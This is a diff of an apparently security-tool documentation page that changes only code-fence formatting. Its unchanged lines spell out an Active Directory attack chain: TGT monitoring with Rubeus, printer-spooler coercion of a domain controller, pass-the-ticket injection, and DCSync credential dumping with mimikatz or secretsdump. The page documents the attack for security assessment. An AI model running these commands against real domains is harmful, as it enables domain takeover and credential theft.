@@ -40,7 +40,7 @@ Log in on the computer configured with unconstrained delegation and open CMD as 
 
 Start monitoring for incoming TGTs using Rubeus:
 
-```bash
+```bash inline
 Rubeus.exe request monitor /user:<target DC DNS name> /interval:5 /nowrap
 ```
 **Step 2: Coerce target DC**
@@ -49,12 +49,12 @@ From any host in the domain, coerce the target DC using printspooler.
 
 Windows:
 
-```bash
+```bash inline
 SpoolSample.exe <target DC DNS name> <compromised computer DNS name>
 ```
 Linux:
 
-```bash
+```bash inline
 printerbug.py '<domain>/<username>:<password>'@<target DC IP> <compromised computer IP>
 
 ```
@@ -67,7 +67,7 @@ Windows:
 
 Inject the DC TGT into memory using Rubeus on any computer in the domain:
 
-```bash
+```bash inline
 Rubeus.exe ptt /ticket:doIFvjCCBbqgAwI...
 ```
 
@@ -75,19 +75,19 @@ Linux:
 
 Save the TGT base64 blob as a .kirbi file:
 
-```bash
+```bash inline
 echo "doIFvjCCBbqgAwI..." | base64 -d | tee ticket.kirbi > /dev/null
 ```
 
 Convert the TGT to ccache format using ticketConverter.py:
 
-```bash
+```bash inline
 ticketConverter.py ticket.kirbi ticket.ccache
 ```
 
 Set the KRB5CCNAME environment variable to the ticket's path:
 
-```bash
+```bash inline
 export KRB5CCNAME=$path_to_ticket.ccache
 ```
 
@@ -97,14 +97,14 @@ Windows:
 
 Use mimikatz to [DCSync](/resources/edges/dc-sync) the domain from the computer where the DC TGT was injected:
 
-```bash
+```bash inline
 lsadump::dcsync /domain:<domain.name> /user:<DOMAIN\targetuser>
 ```
 Linux:
 
 Use secretsdump.py to [DCSync](/resources/edges/dc-sync) the target domain:
 
-```bash
+```bash inline
 secretsdump.py -k -just-dc-user <DOMAIN/targetuser> <target DC DNS name>
 ```
 
